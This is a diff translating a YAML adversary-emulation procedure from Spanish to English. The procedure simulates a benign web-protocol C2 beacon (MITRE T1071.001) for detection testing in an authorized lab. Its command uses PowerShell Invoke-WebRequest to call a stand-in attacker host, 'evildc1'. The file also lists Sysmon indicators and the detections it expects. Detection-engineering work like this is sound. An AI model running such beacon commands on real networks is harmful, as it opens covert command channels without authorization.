@@ -1,31 +1,31 @@
-# T1071.001 - Canal C2 por protocolo web (beacon benigno)
-# Procedimiento de fase 2. Benigno, en laboratorio autorizado. El marcador viaja
-# en la linea de comandos (Sysmon EID 1) para correlacion de nivel 1.
+# T1071.001 - Web protocol C2 channel (benign beacon)
+# Phase 2 procedure. Benign, in an authorized lab. The marker travels
+# on the command line (Sysmon EID 1) for level-1 correlation.
 id: proc-web-c2
 version: 1.0.0
 technique_id: T1071.001
 tactics: [command-and-control]
-name: 'Canal C2 por protocolo web (beacon benigno)'
-description: 'Canal C2 por protocolo web (beacon benigno) (emulacion benigna, marcador en la linea de comandos).'
+name: 'Web protocol C2 channel (benign beacon)'
+description: 'Web protocol C2 channel (benign beacon) (benign emulation, marker on the command line).'
 platform: windows
 executor: powershell
 risk: R3
-source: propio
-license: interno
+source: own
+license: internal
 port: 80
 command: |
   Write-Output "aidversary-run:{marker}"
   powershell -Command "Write-Output aidversary-run:{marker}; Invoke-WebRequest -UseBasicParsing -Uri http://evildc1/aidv/{marker} | Out-Null"
 cleanup: |
   Write-Output "aidversary-run:{marker}"
-  cmd /c echo aidversary-cleanup:{marker} (sin residuo local que limpiar)
-cleanup_verify: 'cmd /c echo verificado-sin-residuo:{marker}'
+  cmd /c echo aidversary-cleanup:{marker} (no local residue to clean)
+cleanup_verify: 'cmd /c echo verified-no-residue:{marker}'
 requires:
-  - 'ejecucion(evildev, jdoe)'
+  - 'execution(evildev, jdoe)'
 provides:
   - 'c2(evildev)'
 telemetry:
-  - description: 'Creacion de proceso con el marcador: Invoke-WebRequest'
+  - description: 'Process creation with the marker: Invoke-WebRequest'
     logsource: sysmon
     event_id: 1
     indicators: ['{marker}', 'Invoke-WebRequest']
@@ -34,4 +34,4 @@ telemetry:
 expected_detections:
   - rule_name: 'AIDV Web Protocol C2 Beacon'
     technique_id: T1071.001
-    description: 'Deteccion de Canal C2 por protocolo web (beacon benigno).'
+    description: 'Detection of Web protocol C2 channel (benign beacon).'
